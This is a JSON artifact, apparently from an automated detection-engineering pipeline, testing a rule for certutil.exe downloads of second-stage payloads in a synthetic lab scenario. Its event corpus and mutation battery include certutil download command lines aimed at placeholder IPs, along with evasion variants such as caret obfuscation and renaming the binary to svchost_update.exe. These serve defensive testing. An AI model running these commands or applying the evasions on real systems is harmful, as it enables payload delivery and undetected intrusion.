@@ -1,0 +1,396 @@
+{
+  "threat": {
+    "source_type": "writeup",
+    "source_ref": "Synthetic incident writeup (defensive lab scenario): On work",
+    "title": "Living-off-the-Land Certutil Download Activity",
+    "summary": "An adversary abused the signed Windows utility certutil.exe to download a second-stage payload over HTTP using command lines. The binary may also be copied and renamed on disk while retaining its PE OriginalFileName and download flags. Detection must account for both standard and renamed certutil download invocations.",
+    "platforms": [
+      "Windows"
+    ],
+    "attack_techniques": [
+      "T1105"
+    ],
+    "iocs": [
+      "certutil.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+      "certutil.exe -verifyctl http://203.0.113.10/stage2.dll",
+      "http://198.51.100.25/payload.exe",
+      "http://203.0.113.10/stage2.dll",
+      "\\Users\\Public\\update-helper.exe",
+      "\\Users\\Public\\util-copy.exe"
+    ],
+    "references": [
+      "Synthetic incident writeup (defensive lab scenario): On workstation ws-01.lab.internal"
+    ],
+    "provenance": "confirmed"
+  },
+  "rule": {
+    "yaml": "logsource:\n  category: file\n\ntitle: Certutil Download Activity via Renamed Binary (T1105)\nlevel: high\ndetection:\n  selection_a:\n    OriginalFileName|startswith: 'CertUtil.exe'\n  selection_b:\n    CommandLine|contains:\n      - '-urlcache'\n      - '-split'\n      - '-verifyctl'\n      - '-f'\n  condition: selection_a and selection_b",
+    "detection": {
+      "selection_a": {
+        "OriginalFileName|startswith": "CertUtil.exe"
+      },
+      "selection_b": {
+        "CommandLine|contains": [
+          "-urlcache",
+          "-split",
+          "-verifyctl",
+          "-f"
+        ]
+      },
+      "condition": "selection_a and selection_b"
+    }
+  },
+  "corpus": {
+    "positives": [
+      {
+        "Image": "\\SystemRoot\\System32\\certutil.exe",
+        "OriginalFileName": "CertUtil.exe",
+        "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+        "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+        "Hostname": "ws-01.lab.internal"
+      },
+      {
+        "Image": "\\SystemRoot\\System32\\certutil.exe",
+        "OriginalFileName": "CertUtil.exe",
+        "CommandLine": "certutil.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+        "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+        "Hostname": "ws-01.lab.internal"
+      },
+      {
+        "Image": "\\SystemRoot\\System32\\certutil.exe",
+        "OriginalFileName": "CertUtil.exe",
+        "CommandLine": "certutil -urlcache -f http://192.0.2.40/tool.bin \\ProgramData\\tool.bin",
+        "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+        "Hostname": "ws-02.lab.internal"
+      }
+    ],
+    "negatives": [
+      {
+        "Image": "\\SystemRoot\\System32\\certutil.exe",
+        "OriginalFileName": "CertUtil.exe",
+        "CommandLine": "certutil.exe -hashfile \\ProgramData\\pkg\\installer.msi SHA256",
+        "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+        "Hostname": "ws-01.lab.internal"
+      },
+      {
+        "Image": "\\SystemRoot\\System32\\certutil.exe",
+        "OriginalFileName": "CertUtil.exe",
+        "CommandLine": "certutil.exe -store my",
+        "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+        "Hostname": "ws-01.lab.internal"
+      },
+      {
+        "Image": "\\SystemRoot\\System32\\certutil.exe",
+        "OriginalFileName": "CertUtil.exe",
+        "CommandLine": "certutil.exe -decode \\Temp\\cert.b64 \\Temp\\cert.der",
+        "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+        "Hostname": "ws-02.lab.internal"
+      },
+      {
+        "Image": "\\SystemRoot\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "PowerShell.EXE",
+        "CommandLine": "powershell.exe -Command Invoke-WebRequest http://192.0.2.15/pkg/app.msi -OutFile \\Temp\\app.msi",
+        "ParentImage": "\\SystemRoot\\System32\\services.exe",
+        "Hostname": "srv-files-02.lab.internal"
+      }
+    ],
+    "notes": "Loaded synthetic corpus from synthetic_events.json"
+  },
+  "evaluation": {
+    "tp": 3,
+    "fp": 0,
+    "tn": 4,
+    "fn": 0,
+    "precision": 1.0,
+    "recall": 1.0,
+    "f1": 1.0,
+    "positives_total": 3,
+    "negatives_total": 4,
+    "passed": true,
+    "failures": []
+  },
+  "adversarial": {
+    "mutations": [
+      {
+        "id": "p0-casing",
+        "mutation_class": "casing",
+        "severity": "low",
+        "description": "Uppercase the entire command line",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "CERTUTIL.EXE -URLCACHE -SPLIT -F HTTP://198.51.100.25/PAYLOAD.EXE \\TEMP\\PAYLOAD.EXE",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p0-whitespace",
+        "mutation_class": "whitespace",
+        "severity": "low",
+        "description": "Pad inter-token whitespace",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe   -urlcache   -split   -f   http://198.51.100.25/payload.exe   \\Temp\\payload.exe",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p0-caret",
+        "mutation_class": "obfuscation",
+        "severity": "medium",
+        "description": "Caret-insert into the binary token (certutil\u2192c^ertutil)",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "c^ertutil.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p0-rename",
+        "mutation_class": "binary-rename",
+        "severity": "high",
+        "description": "Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\svchost_update.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "svchost_update.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p0-relocate",
+        "mutation_class": "path-relocation",
+        "severity": "low",
+        "description": "Run the same binary from a user-writable directory",
+        "event": {
+          "Image": "\\Users\\Public\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p1-casing",
+        "mutation_class": "casing",
+        "severity": "low",
+        "description": "Uppercase the entire command line",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "CERTUTIL.EXE -VERIFYCTL -F -SPLIT HTTP://203.0.113.10/STAGE2.DLL \\TEMP\\STAGE2.DLL",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p1-whitespace",
+        "mutation_class": "whitespace",
+        "severity": "low",
+        "description": "Pad inter-token whitespace",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe   -verifyctl   -f   -split   http://203.0.113.10/stage2.dll   \\Temp\\stage2.dll",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p1-caret",
+        "mutation_class": "obfuscation",
+        "severity": "medium",
+        "description": "Caret-insert into the binary token (certutil\u2192c^ertutil)",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "c^ertutil.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p1-rename",
+        "mutation_class": "binary-rename",
+        "severity": "high",
+        "description": "Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\svchost_update.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "svchost_update.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p1-relocate",
+        "mutation_class": "path-relocation",
+        "severity": "low",
+        "description": "Run the same binary from a user-writable directory",
+        "event": {
+          "Image": "\\Users\\Public\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p2-casing",
+        "mutation_class": "casing",
+        "severity": "low",
+        "description": "Uppercase the entire command line",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "CERTUTIL -URLCACHE -F HTTP://192.0.2.40/TOOL.BIN \\PROGRAMDATA\\TOOL.BIN",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p2-whitespace",
+        "mutation_class": "whitespace",
+        "severity": "low",
+        "description": "Pad inter-token whitespace",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil   -urlcache   -f   http://192.0.2.40/tool.bin   \\ProgramData\\tool.bin",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p2-caret",
+        "mutation_class": "obfuscation",
+        "severity": "medium",
+        "description": "Caret-insert into the binary token (certutil\u2192c^ertutil)",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "c^ertutil -urlcache -f http://192.0.2.40/tool.bin \\ProgramData\\tool.bin",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p2-rename",
+        "mutation_class": "binary-rename",
+        "severity": "high",
+        "description": "Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "event": {
+          "Image": "\\SystemRoot\\System32\\svchost_update.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "svchost_update -urlcache -f http://192.0.2.40/tool.bin \\ProgramData\\tool.bin",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        },
+        "evaded": false
+      },
+      {
+        "id": "p2-relocate",
+        "mutation_class": "path-relocation",
+        "severity": "low",
+        "description": "Run the same binary from a user-writable directory",
+        "event": {
+          "Image": "\\Users\\Public\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil -urlcache -f http://192.0.2.40/tool.bin \\ProgramData\\tool.bin",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        },
+        "evaded": false
+      }
+    ],
+    "total": 15,
+    "evaded": 0,
+    "evasion_rate": 0.0,
+    "high_severity_evasions": [],
+    "survived": true
+  },
+  "coverage": {
+    "verdict": "real-coverage",
+    "rationale": [
+      "Validated first-version detection: fires on all 3 positives, silent on all 4 benign events, and caught every real attack the adversary threw. It also resisted all 15 mechanical mutations."
+    ],
+    "remediation": []
+  },
+  "gate": {
+    "blast_radius": 0.1793,
+    "capability_delta": 0.7,
+    "score": 0.1255,
+    "tier": "HUMAN_REQUIRED",
+    "requires_human": true,
+    "approval_token": null,
+    "rationale": [
+      "blast: severity=high(0.80) \u00d7 action=alert-only(0.35), fp_rate=0.00, scope=single(0.55), prod=True \u2192 0.18",
+      "capability \u0394: base 0.15 +egress 0.35 +prod 0.20 \u2192 0.70",
+      "STRUCTURAL: egress \u2192 human approval mandatory (harness holds the privilege); tier AUTO_OK\u2192HUMAN_REQUIRED"
+    ]
+  },
+  "content_hash": "sha256:2548dbf4e5d0237b61a1aebd47b7f75c528703df9f10e7c350ba3c105f4088b7",
+  "mode": "ollama",
+  "convergence": [
+    {
+      "round": 1,
+      "rule_id": "certutil-urlcache-download-v1",
+      "rule_title": "Certutil Remote File Download (T1105)",
+      "level": "high",
+      "verdict": "brittle",
+      "tp": 3,
+      "fp": 0,
+      "fn": 0,
+      "battery_evaded": 3,
+      "redteam_proposed": 0,
+      "redteam_verified": 0,
+      "evasions": [
+        "Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass"
+      ],
+      "remediation": [
+        "[hardening] close mechanical evasion \u2014 binary-rename: Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "[hardening] close mechanical evasion \u2014 binary-rename: Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "[hardening] close mechanical evasion \u2014 binary-rename: Rename the binary on disk (certutil.exe\u2192svchost_update.exe) \u2014 Image-only rules bypass",
+        "Re-run the adversarial round with a model that will perform the red-team role."
+      ],
+      "outcome": "repair"
+    },
+    {
+      "round": 2,
+      "rule_id": "81c747be0de8",
+      "rule_title": "Certutil Download Activity via Renamed Binary (T1105)",
+      "level": "high",
+      "verdict": "real-coverage",
+      "tp": 3,
+      "fp": 0,
+      "fn": 0,
+      "battery_evaded": 0,
+      "redteam_proposed": 2,
+      "redteam_verified": 0,
+      "evasions": [],
+      "remediation": [],
+      "outcome": "converged"
+    }
+  ]
+}
